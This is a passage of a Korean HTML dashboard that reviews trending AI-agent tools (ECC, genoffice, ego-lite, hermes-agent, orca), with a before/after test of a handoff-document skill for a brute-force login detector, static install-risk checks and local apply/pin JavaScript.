class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>스킬 없이 4/4 → 스킬 적용 4/4 통과(차이 없음), 출력 토큰 1082 → 1387.</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>4/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>목표와 확정된 결정(300초 경계, 화이트리스트)이 포함되어 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;차이 &lt; 300일 때만 같은 윈도다&quot;, &quot;`10.0.0.5`는 탐지에서 제외한다&quot;. 스킬 적용: &quot;정확히 300초이면 같은 윈도에 포함하지 않는다&quot;, &quot;`10.0.0.5`는 탐지 대상에서 제외한다&quot;. 두 답 모두 목표 문장도 적었다.</p></details></li><li><span>건드린 파일과 통과/실패한 검사가 구분되어 적혀 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>두 답 모두 수정 파일로 detect_bruteforce.py와 tests/test_window.py를 적었다. 표에서는 test_parse.py가 &#x27;통과 (2 passed)&#x27;, test_boundary_300s가 &#x27;**실패**&#x27;로 나뉜다.</p></details></li><li><span>폐기한 접근(정규식 파서)과 그 이유가 적혀 있어 반복을 막는다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;타임존이 들어간 로그 줄에서 깨져서 버렸다. 같은 방식으로 되돌아가지 말 것.&quot; 스킬 적용: &quot;타임존이 포함된 줄에서 깨져서 버렸다. 같은 방식으로 되돌아가지 않는다.&quot;</p></details></li><li><span>남은 일 3가지와 Codex의 첫 행동이 구체적(실패 테스트 재실행 등)이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>두 답 모두 남은 일 3가지(윈도 로직, 화이트리스트, CSV)를 적고, 첫 행동으로 `pytest tests/test_window.py::test_boundary_300s -x` 실행 후 `&lt;`/`&lt;=` 비교부 확인을 제시했다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>문서 작성만으로는 이득이 안 보였다. 실제 세션 로그 검색이 핵심이라 바이너리 설치 후 별도 확인이 필요하다.</div><div><b>출력 길이 (비용 참고)</b>1,082 → 1,387 토큰 (+28%)</div><div><b>한계</b>deja 바이너리와 실제 세션 인덱스는 쓰지 않은 텍스트 시험이라 핵심 기능은 시험하지 못했다. 적용 쪽은 실제 파일 우선 같은 주의사항을 더 넣었다.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>핸드오프 지시문이 있으면 에이전트를 바꿔도 목표·결정·파일·검사·남은 일이 빠짐없이 전달된다.</span><b>과제</b><span>Claude Code에서 Codex로 탐지 스크립트 작업을 넘기는 인수인계 문서를 작성하게 한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>목표와 확정된 결정 포함</li><li>건드린 파일과 통과/실패 검사 구분</li><li>폐기한 접근과 이유</li><li>남은 일 3가지와 구체적인 첫 행동</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아짐.</span><b>측정 안 될 때</b><span>실행이 안 되면 README 정적 점검으로 대체.</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>Claude Code 세션에서 detect_bruteforce.py 탐지 스크립트를 작업하다가 Codex 로 넘겨야 한다. 지금까지: 목표=같은 IP 5분 내 실패 5회 이상 탐지. 결정=300초 정확 경계는 포함 안 함, 화이트리스트 10.0.0.5 제외. 수정한 파일=detect_bruteforce.py, tests/test_window.py. 통과한 검사=pytest tests/test_parse.py (2 passed). 실패한 검사=tests/test_window.py::test_boundary_300s. 폐기한 접근=정규식 한 줄 파서(타임존 줄에서 깨져서 버림). 남은 일=윈도 로직 수정, 화이트리스트 처리, CSV 출력. 다음 에이전트(Codex)에게 전달할 인수인계 문서를 작성하라. 그리고 Codex 입장에서 이 문서만 보고 바로 할 첫 행동을 말하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>인수인계: detect_bruteforce.py (Claude Code → Codex)</h1>
+<h2>목표</h2>
+<p>같은 IP에서 5분(300초) 이내에 로그인 실패가 5회 이상이면 브루트포스로 탐지한다.</p>
+<h2>확정된 결정</h2>
+<ul>
+<li><strong>윈도 경계:</strong> 300초 정확 경계는 포함하지 않는다. 두 이벤트의 시간차가 정확히 300초이면 같은 윈도로 보지 않는다. 즉 <code>차이 &lt; 300</code>일 때만 같은 윈도다.</li>
+<li><strong>화이트리스트:</strong> <code>10.0.0.5</code>는 탐지에서 제외한다.</li>
+</ul>
+<h2>수정한 파일</h2>
+<ul>
+<li><code>detect_bruteforce.py</code></li>
+<li><code>tests/test_window.py</code></li>
+</ul>
+<h2>검사 상태</h2>
+<table>
+<thead>
+<tr>
+<th>검사</th>
+<th>결과</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>pytest tests/test_parse.py</code></td>
+<td>통과 (2 passed)</td>
+</tr>
+<tr>
+<td><code>tests/test_window.py::test_boundary_300s</code></td>
+<td><strong>실패</strong> (원인은 아직 확인 안 됨)</td>
+</tr>
+</tbody>
+</table>
+<h2>폐기한 접근</h2>
+<ul>
+<li><strong>정규식 한 줄 파서:</strong> 타임존이 들어간 로그 줄에서 깨져서 버렸다. 같은 방식으로 되돌아가지 말 것.</li>
+</ul>
+<h2>남은 일 (순서대로)</h2>
+<ol>
+<li>윈도 로직 수정: 위 경계 결정에 맞춰 <code>test_boundary_300s</code>를 통과시킨다.</li>
+<li>화이트리스트 처리: <code>10.0.0.5</code> 제외 구현 (결정만 됐고 구현은 아직 안 됨).</li>
+<li>CSV 출력 구현.</li>
+</ol>
+<h2>주의</h2>
+<ul>
+<li>실패 원인이 코드 버그인지 테스트 기대값 오류인지는 아직 모른다. 위 경계 결정을 기준으로 판단하고, 테스트를 고칠 때는 결정과 일치하는지 확인할 것.</li>
+<li><code>test_parse.py</code>는 통과 상태이므로 파서 변경 시 회귀를 확인할 것.</li>
+</ul>
+<hr />
+<h2>Codex의 첫 행동</h2>
+<p><code>pytest tests/test_window.py::test_boundary_300s -x</code>를 실행해 실패 메시지(기대값과 실제값)를 확인한다. 그다음 <code>detect_bruteforce.py</code>의 윈도 비교 부분(<code>&lt;</code>와 <code>&lt;=</code>, 경계 처리)을 열어 "정확히 300초는 제외" 결정과 맞는지 대조한다.</p></div><div class='col'><h4>스킬 적용</h4><h1>인수인계: detect_bruteforce.py (Claude Code → Codex)</h1>
+<h2>목표</h2>
+<p>같은 IP에서 5분(300초) 이내에 로그인 실패가 5회 이상이면 브루트포스로 탐지한다.</p>
+<h2>확정된 결정</h2>
+<ul>
+<li><strong>윈도 경계</strong>: 두 이벤트의 간격이 정확히 300초이면 같은 윈도에 포함하지 않는다. 즉 상한은 배타적(exclusive)이다.</li>
+<li><strong>화이트리스트</strong>: <code>10.0.0.5</code>는 탐지 대상에서 제외한다.</li>
+</ul>
+<h2>수정한 파일</h2>
+<ul>
+<li><code>detect_bruteforce.py</code></li>
+<li><code>tests/test_window.py</code></li>
+</ul>
+<h2>검사 상태</h2>
+<table>
+<thead>
+<tr>
+<th>검사</th>
+<th>결과</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>pytest tests/test_parse.py</code></td>
+<td>통과 (2 passed)</td>
+</tr>
+<tr>
+<td><code>tests/test_window.py::test_boundary_300s</code></td>
+<td><strong>실패</strong></td>
+</tr>
+</tbody>
+</table>
+<h2>폐기한 접근</h2>
+<p>정규식 한 줄 파서. 타임존이 포함된 줄에서 깨져서 버렸다. 같은 방식으로 되돌아가지 않는다.</p>
+<h2>남은 일</h2>
+<ol>
+<li><strong>윈도 로직 수정</strong>: <code>test_boundary_300s</code>를 통과시킨다. 정확히 300초 간격은 윈도 밖이어야 한다.</li>
+<li><strong>화이트리스트 처리</strong>: <code>10.0.0.5</code>를 제외한다.</li>
+<li><strong>CSV 출력</strong>: 탐지 결과를 CSV로 출력한다.</li>
+</ol>
+<h2>중단 지점과 주의사항</h2>
+<ul>
+<li>윈도 경계 로직이 아직 결정(배타적 경계)과 맞지 않는 상태로 보인다. 이는 실패 테스트로 추정한 것이므로 코드에서 직접 확인해야 한다.</li>
+<li>이 문서는 사용자가 제공한 요약이다. 세션 원문 기록에서 추출한 것이 아니므로, 코드나 테스트와 어긋나는 부분은 실제 파일을 기준으로 한다.</li>
+<li><code>test_parse.py</code>가 통과 중이므로 파서는 건드리지 않는다. 수정 후에도 재실행해 회귀가 없는지 확인한다.</li>
+<li>푸시, 삭제 같은 외부 변경 작업은 사용자 확인 없이 하지 않는다.</li>
+</ul>
+<hr />
+<h2>Codex의 첫 행동</h2>
+<p>실패를 먼저 재현한다.</p>
+<pre><code>pytest tests/test_window.py::test_boundary_300s -x
+</code></pre>
+<p>실패 메시지로 기대값과 실제값을 확인한 뒤, <code>detect_bruteforce.py</code>의 윈도 비교 부분(<code>&lt;=</code> 300 대 <code>&lt; 300</code> 같은 경계 조건)을 찾아 결정에 맞게 고친다. 그다음 <code>tests/test_window.py</code> 전체와 <code>tests/test_parse.py</code>를 돌려 확인하고, 화이트리스트와 CSV 출력으로 넘어간다.</p></div></div></details><p class='src'><a href='https://github.com/vshulcz/deja-vu'>https://github.com/vshulcz/deja-vu</a></p></div></section><section class='detail' id='d6' role='dialog' aria-modal='true' aria-labelledby='h6'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>6위 · 하네스 · JavaScript</div><h2 id='h6'>ECC<span class='own'>affaan-m</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>323.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.3k 이번 주</span></div></div><button class='pin' data-name='affaan-m/ECC' data-kw='[&quot;beyond&quot;, &quot;development&quot;, &quot;ecc&quot;, &quot;harness&quot;, &quot;instincts&quot;, &quot;memory&quot;, &quot;optimization&quot;, &quot;performance&quot;, &quot;research-first&quot;, &quot;security&quot;, &quot;system&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>Claude Code 플러그인(ecc@ecc)과 npx 설치기로 스킬, 에이전트, 명령, 훅을 한꺼번에 설치하는 하네스다. Claude Code, Codex, Kimi Code는 안내형 설치를 지원하고 Cursor, Gemini, OpenCode 등은 어댑터로 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>npx ecc-universal@2.2.3 setup 안내형 설치</li><li>스킬·에이전트·명령·훅 번들</li><li>여러 에이전트 동시 설치 지원</li><li>doctor와 --dry-run으로 사전 점검</li><li>중복 설치 금지 경고와 Reset/Uninstall 절차</li><li>비공식 미러 주의 경고</li></ul><div class='apply' data-name='affaan-m/ECC'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>스킬·훅·명령을 한꺼번에 설치하는 번들이라 하나의 SKILL.md로 효과를 잴 수 없다.</div></div><b>정적 점검 결과</b><ul><li>Claude Code 2.1+가 PATH에 있어야 설치기가 동작한다고 하는데 내 환경은 claude CLI가 PATH에 없다</li><li>플러그인 설치와 수동 전체 설치를 겹치면 중복되므로 한 방법만 써야 한다</li><li>훅과 명령이 추가돼 기존 설정과 충돌 가능</li><li>업무를 늘리는 것을 피하려는 기준에 비춰 설정 부담이 큼</li><li>ECC Pro는 유료이고 OSS는 무료</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>번들 스킬·훅이 세션 연속성과 반복 작업 자동화를 돕는다.</span><b>과제</b><span>설치 후 로그 분석 작업에서 번들 스킬이 쓰이는지 확인한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>설치·제거가 15분 안에 된다</li><li>기존 설정과 충돌하지 않는다</li><li>필요한 스킬만 켜진다</li></ul></span><b>통과 기준</b><span>충돌 없이 설치·제거되고 필요한 스킬이 쓰이면 통과.</span><b>측정 안 될 때</b><span>스킬이 수십 개인 번들이라 하나만 골라 전·후를 잴 수 없어 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/affaan-m/ECC'>https://github.com/affaan-m/ECC</a></p></div></section><section class='detail' id='d7' role='dialog' aria-modal='true' aria-labelledby='h7'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>7위 · 앱 · TypeScript</div><h2 id='h7'>genoffice<span class='own'>genspark-ai</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>15k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.5k 이번 주</span></div></div><button class='pin' data-name='genspark-ai/genoffice' data-kw='[&quot;bring&quot;, &quot;built-in&quot;, &quot;create&quot;, &quot;docs&quot;, &quot;docx&quot;, &quot;edit&quot;, &quot;editors&quot;, &quot;files&quot;, &quot;genoffice&quot;, &quot;html&quot;, &quot;key&quot;, &quot;linux&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>macOS, Windows, Linux용 데스크톱 오피스 앱이다. 네이티브 docx/xlsx/pptx를 열고 저장하며 AI 에이전트가 변경 내용을 추적 변경으로 보여 준다. genoffice CLI와 에이전트 스킬로 Claude Code, Codex, Cursor 등이 문서를 만들고 편집할 수 있다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>실제 Office 형식 유지(편집한 부분만 다시 씀)</li><li>AI 편집을 추적 변경과 롤백으로 검토</li><li>로컬 SQLite 전문 검색</li><li>내 키 사용(Claude, OpenAI, Gemini 등)</li><li>genoffice CLI와 MCP 서버(도구 29개)</li><li>npx skills add genspark-ai/genoffice로 스킬 설치</li></ul><div class='apply' data-name='genspark-ai/genoffice'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>내 trials 기록에 pdf·xlsx 문서 스킬을 이미 잘 쓰고 있어 같은 류를 재시험하지 않았다.</div></div><b>정적 점검 결과</b><ul><li>데스크톱 앱 설치가 필요하다(Windows 설치 파일)</li><li>AI 호출은 선택한 제공자로 나가고 CLI·MCP는 숨김 설정을 무시한다고 README에 적혀 있다</li><li>목표(보안 로그 분석)와 직접 관련이 적다</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>에이전트가 보고서 문서를 직접 만들어 분석 결과 정리 작업이 줄어든다.</span><b>과제</b><span>분석 결과를 docx 보고서로 만들게 한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>docx가 정상으로 열린다</li><li>수정 이력이 남는다</li><li>설치가 15분 안에 된다</li></ul></span><b>통과 기준</b><span>정상 문서가 생성되면 통과.</span><b>측정 안 될 때</b><span>문서 스킬은 이미 써본 같은 류라 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/genspark-ai/genoffice'>https://github.com/genspark-ai/genoffice</a></p></div></section><section class='detail' id='d8' role='dialog' aria-modal='true' aria-labelledby='h8'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>8위 · 앱 · JavaScript</div><h2 id='h8'>ego-lite<span class='own'>citrolabs</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>28.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.3k 이번 주</span></div></div><button class='pin' data-name='citrolabs/ego-lite' data-kw='[&quot;automation&quot;, &quot;browser&quot;, &quot;config&quot;, &quot;cost&quot;, &quot;disturbing&quot;, &quot;ego&quot;, &quot;fastest&quot;, &quot;lite&quot;, &quot;logged-in&quot;, &quot;sharing&quot;, &quot;state&quot;, &quot;zero&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>에이전트가 자체 Space에서 브라우저 작업을 하고 사용자는 자기 탭을 계속 쓰는 데스크톱 브라우저다. ego-browser 스킬을 에이전트 스킬 폴더에 추가하며 macOS와 Windows를 지원한다. Linux는 로드맵이다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>에이전트 전용 Space로 사용자 탭과 분리</li><li>Chrome 데이터(로그인, 쿠키, 확장) 이전 선택</li><li>페이지를 구조화 텍스트로 읽는 Snapshot</li><li>코드 기반 접근으로 복잡한 작업에서 토큰 절감을 주장</li><li>npx skills add citrolabs/ego-lite 설치</li><li>에이전트가 설치를 안내하는 방식 지원</li></ul><div class='apply' data-name='citrolabs/ego-lite'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>앱 설치와 Chrome 로그인·쿠키 이전이 필요해 격리 없이 실행하지 않았다.</div></div><b>정적 점검 결과</b><ul><li>Chrome 데이터 이전을 선택하면 에이전트가 내 로그인·쿠키에 접근하게 된다</li><li>첫 실행 때 앱 설치를 안내하며 데이터는 기기에 둔다고 README에 적혀 있다</li><li>제품 신호 수집이 있다고 명시</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>로그인된 브라우저 상태를 공유하면 웹 기반 위협 인텔 조회를 자동화할 수 있다.</span><b>과제</b><span>로그인된 웹 콘솔에서 IP 평판 조회를 자동화한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>내 탭을 방해하지 않는다</li><li>로그인 상태로 조회가 된다</li><li>설치가 15분 안에 된다</li></ul></span><b>통과 기준</b><span>조회가 자동으로 끝나면 통과.</span><b>측정 안 될 때</b><span>브라우저 앱 설치와 Chrome 데이터 이전이 필요해 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/citrolabs/ego-lite'>https://github.com/citrolabs/ego-lite</a></p></div></section><section class='detail' id='d9' role='dialog' aria-modal='true' aria-labelledby='h9'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>9위 · 하네스 · Python</div><h2 id='h9'>hermes-agent<span class='own'>NousResearch</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>273.2k</b></span><span class='wk' title='이번 주 늘어난 스타'>+3.8k 이번 주</span></div></div><button class='pin' data-name='NousResearch/hermes-agent' data-kw='[&quot;grows&quot;, &quot;hermes&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>Nous Research가 만든 독립 에이전트로 TUI와 메신저 게이트웨이로 쓴다. 스킬 자동 생성, 메모리, FTS5 세션 검색, 내장 cron 스케줄러, 하위 에이전트 병렬 실행을 갖췄다. Windows 네이티브 PowerShell 설치를 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>복잡한 작업 뒤 스킬 자동 생성과 개선</li><li>FTS5 세션 검색으로 세션 간 회상</li><li>자연어로 설정하는 cron 자동화</li><li>하위 에이전트 병렬 실행</li><li>로컬·Docker·SSH 등 6개 터미널 백엔드</li><li>hermes setup에서 ~/.claude, ~/.codex 등을 가져오기</li></ul><div class='apply' data-name='NousResearch/hermes-agent'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>스킬이 아니라 독립 에이전트 전체라 SKILL.md 지시문 전·후 비교가 성립하지 않는다.</div></div><b>정적 점검 결과</b><ul><li>install.ps1을 iex로 실행하고 Python, Node 등을 함께 설치한다</li><li>설치 중 가져오기가 내 ~/.claude, ~/.codex 설정을 읽는다</li><li>백신이 uv.exe를 오탐할 수 있다고 README에 안내돼 있다</li><li>내 Claude Code·Codex·Gemini 워크플로를 바꾸는 별도 에이전트 추가라 업무를 늘릴 수 있다</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>세션 기억과 cron으로 반복 로그 분석을 무인 자동화할 수 있다.</span><b>과제</b><span>매일 로그를 점검해 리포트를 보내는 작업을 설정한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>예약 작업이 무인으로 돈다</li><li>이전 세션 내용을 기억한다</li><li>설치가 15분 안에 끝난다</li></ul></span><b>통과 기준</b><span>예약 실행과 기억 회상이 확인되면 통과.</span><b>측정 안 될 때</b><span>새 에이전트 전체를 설치해야 해 스킬 전·후 비교가 불가능, 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/NousResearch/hermes-agent'>https://github.com/NousResearch/hermes-agent</a></p></div></section><section class='detail' id='d10' role='dialog' aria-modal='true' aria-labelledby='h10'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>10위 · 앱 · TypeScript</div><h2 id='h10'>orca<span class='own'>stablyai</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>187k</b></span><span class='wk' title='이번 주 늘어난 스타'>+19.9k 이번 주</span></div></div><button class='pin' data-name='stablyai/orca' data-kw='[&quot;agy&quot;, &quot;available&quot;, &quot;bots&quot;, &quot;desktop&quot;, &quot;e.g&quot;, &quot;fleet&quot;, &quot;grok&quot;, &quot;mobile&quot;, &quot;orca&quot;, &quot;remote&quot;, &quot;runtime&quot;, &quot;subscription&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>macOS, Windows, Linux 데스크톱과 모바일 앱으로 쓰는 오픈소스 에이전트 IDE다. Slack·Linear·GitHub에서 봇에게 일을 시키면 내 Claude Code나 Codex로 실행하고, 코디네이터가 작업자 에이전트를 각자 작업 공간에서 병렬로 돌린다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>Slack·Linear·GitHub에서 요청하는 Orca Bots</li><li>코디네이터가 작업자 에이전트로 일을 분할</li><li>채팅 UI와 터미널 사이 대화 이동</li><li>SSH 호스트 등 원격 실행과 모바일 알림</li><li>AI diff에 줄 단위 주석을 달아 피드백</li><li>플러그인과 orca-cli 등 스킬 제공</li></ul><div class='apply' data-name='stablyai/orca'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>–</b><span>실측 불가</span></div><div class='hl'>실행하지 않음. 정적 점검만 했다.</div><div class='muted'>SKILL.md 하나로 효과를 잴 수 없는 앱이고 설치가 필요해 실행하지 않았다.</div></div><b>정적 점검 결과</b><ul><li>Windows 설치 파일(.exe)을 받아 설치한다</li><li>봇이 Slack·Linear·GitHub와 연동되므로 권한 범위를 따로 점검해야 한다</li><li>관리할 에이전트가 늘어 업무를 줄이기보다 늘릴 수 있다</li></ul><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>여러 에이전트를 병렬로 돌려 반복 분석 작업에 쓰는 손을 줄인다.</span><b>과제</b><span>여러 로그 파일 분석을 작업자 에이전트로 나눠 실행한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>병렬 작업이 정상 완료된다</li><li>결과를 한 곳에서 검토할 수 있다</li><li>설치가 15분 안에 된다</li></ul></span><b>통과 기준</b><span>병렬 결과가 모여 검토되면 통과.</span><b>측정 안 될 때</b><span>데스크톱 앱 설치가 필요해 정적 점검으로 대체.</span></div></details><p class='src'><a href='https://github.com/stablyai/orca'>https://github.com/stablyai/orca</a></p></div></section></div><script>
+document.querySelectorAll('.ask button').forEach(b => b.addEventListener('click', async () => {
+  const box = b.closest('.ask'), r = box.querySelector('.r');
+  if (!location.protocol.startsWith('http')) { r.textContent = 'python prefs.py serve 로 열어야 보낼 수 있어요'; return; }
+  box.querySelectorAll('button').forEach(x => x.disabled = true); r.textContent = '처리 중…';
+  const res = await (await fetch('/api/digest', {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({date: document.body.dataset.date, send: b.dataset.send === '1'})})).json();
+  box.innerHTML = '<span class="r">' + res.msg + '</span>';
+}));
+const DATE = document.body.dataset.date, served = location.protocol.startsWith('http');
+function setApplied(box, on, msg) {
+  const go = box.querySelector('.go'), un = box.querySelector('.undo'), how = box.querySelector('.how');
+  go.textContent = on ? '적용됨' : '적용'; go.classList.toggle('done', on); go.disabled = on; un.hidden = !on;
+  if (msg !== undefined) how.textContent = msg;
+}
+if (served) fetch('/api/applied').then(r => r.json()).then(m => document.querySelectorAll('.apply').forEach(b => {
+  if (m[b.dataset.name] !== undefined) setApplied(b, true, m[b.dataset.name]);
+}));
+document.querySelectorAll('.apply button').forEach(b => b.addEventListener('click', async () => {
+  const box = b.parentElement, how = box.querySelector('.how'), name = box.dataset.name, undo = b.classList.contains('undo');
+  if (!served) { how.textContent = '터미널에서: python apply.py ' + DATE + ' "' + name + '"' + (undo ? ' --undo' : '') + '  (python prefs.py serve 로 열면 버튼으로 돼요)'; return; }
+  box.querySelectorAll('button').forEach(x => x.disabled = true); how.className = 'how'; how.textContent = undo ? '되돌리는 중…' : '설치하는 중…';
+  let res;
+  try { res = await (await fetch(undo ? '/api/undo' : '/api/apply', {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({date: DATE, name})})).json(); }
+  catch (_) { res = {ok: false, msg: '서버에 닿지 못했어요. python prefs.py serve 가 켜져 있는지 봐 주세요'}; }
+  box.querySelectorAll('button').forEach(x => x.disabled = false);
+  how.className = 'how ' + (res.ok ? 'ok' : 'err');
+  if (res.ok) setApplied(box, !!res.applied, res.msg); else { how.textContent = res.msg; setApplied(box, box.querySelector('.go').classList.contains('done')); how.textContent = res.msg; }
+}));
+document.querySelectorAll('.pin').forEach(b => b.addEventListener('click', async ev => {
+  ev.preventDefault(); ev.stopPropagation();
+  const name = b.dataset.name, on = !b.classList.contains('on');
+  const all = document.querySelectorAll('.pin[data-name="' + CSS.escape(name) + '"]');
+  all.forEach(x => { x.classList.toggle('on', on); x.setAttribute('aria-pressed', on); });
+  if (!served) return;
+  const r = await fetch('/api/pref', {method: 'POST', headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({cmd: on ? 'pin' : 'unpin', name, keywords: JSON.parse(b.dataset.kw || '[]')})});
+  if (!r.ok) all.forEach(x => { x.classList.toggle('on', !on); x.setAttribute('aria-pressed', !on); });
+}));
+if (served) fetch('/api/pinned').then(r => r.json()).then(list => document.querySelectorAll('.pin').forEach(x => {
+  const on = list.includes(x.dataset.name); x.classList.toggle('on', on); x.setAttribute('aria-pressed', on);
+}));
+</script></html>
